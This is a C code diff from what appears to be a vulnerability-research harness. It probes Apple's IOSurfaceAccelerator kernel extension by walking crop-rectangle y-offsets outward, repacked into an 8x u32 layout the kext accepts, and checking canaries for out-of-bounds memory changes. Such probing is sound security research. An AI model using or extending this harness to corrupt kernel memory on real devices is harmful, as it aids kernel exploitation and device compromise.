@@ -313,7 +313,8 @@ static void probe_crop_offsets(IOSurfaceAcceleratorRef acc, IOSurfaceRef src, IO
 }
 
 static void probe_crop_cgrect_targeted(IOSurfaceAcceleratorRef acc, IOSurfaceRef src, IOSurfaceRef dst) {
-    // Correct-looking API layout first. Start at the surface edge and walk out.
+    // The safe test uses this 8x u32 packing and is accepted by the kext.
+    // Walk the source-y and destination-y fields outward and check canaries.
     const int64_t src_offsets[] = { 0x20, 0x40, 0x80, 0x100, 0x200, 0x400, 0x800, 0x1000, 0x2000 };
     const int64_t dst_offsets[] = { 0x10, 0x20, 0x40, 0x80, 0x100, 0x200, 0x400, 0x800, 0x1000 };
     uint32_t cmd = 0;
@@ -324,26 +325,22 @@ static void probe_crop_cgrect_targeted(IOSurfaceAcceleratorRef acc, IOSurfaceRef
 
     for (size_t i = 0; i < sizeof(src_offsets)/sizeof(src_offsets[0]); i++) {
         int64_t o = src_offsets[i];
-        CropCGRect2 a;
-        a.src = CGRectMake(0, (CGFloat)o, 32, 32);
-        a.dst = CGRectMake(0, 0, 16, 16);
-        mark_case("target", "CGRect2 src.y", o, 0, 0, 0);
+        CropU32_8 a = { 0, (uint32_t)o, 32, 32, 0, 0, 16, 16 };
+        mark_case("target", "u32_8 sy", o, 0, 0, 0);
         IOReturn kr = call_transform(acc, src, dst, &a, &cmd);
-        log_case("target", "CGRect2 src.y", o, 0, 0, 0, kr, cmd);
-        append_case_line("canary src.y off=0x%llx changed=%d\n",
+        log_case("target", "u32_8 sy", o, 0, 0, 0, kr, cmd);
+        append_case_line("canary u32_8 sy off=0x%llx changed=%d\n",
                          (unsigned long long)o, canaries_check());
     }
 
     for (size_t i = 0; i < sizeof(dst_offsets)/sizeof(dst_offsets[0]); i++) {
         int64_t o = dst_offsets[i];
-        CropCGRect2 a;
-        a.src = CGRectMake(0, 0, 32, 32);
-        a.dst = CGRectMake(0, (CGFloat)o, 16, 16);
-        mark_case("target", "CGRect2 dst.y", o, 0, 0, 0);
+        CropU32_8 a = { 0, 0, 32, 32, 0, (uint32_t)o, 16, 16 };
+        mark_case("target", "u32_8 dy", o, 0, 0, 0);
         IOReturn kr = call_transform(acc, src, dst, &a, &cmd);
-        log_case("target", "CGRect2 dst.y", o, 0, 0, 0, kr, cmd);
+        log_case("target", "u32_8 dy", o, 0, 0, 0, kr, cmd);
         int changed = canaries_check();
-        append_case_line("canary dst.y off=0x%llx changed=%d\n",
+        append_case_line("canary u32_8 dy off=0x%llx changed=%d\n",
                          (unsigned long long)o, changed);
     }
 
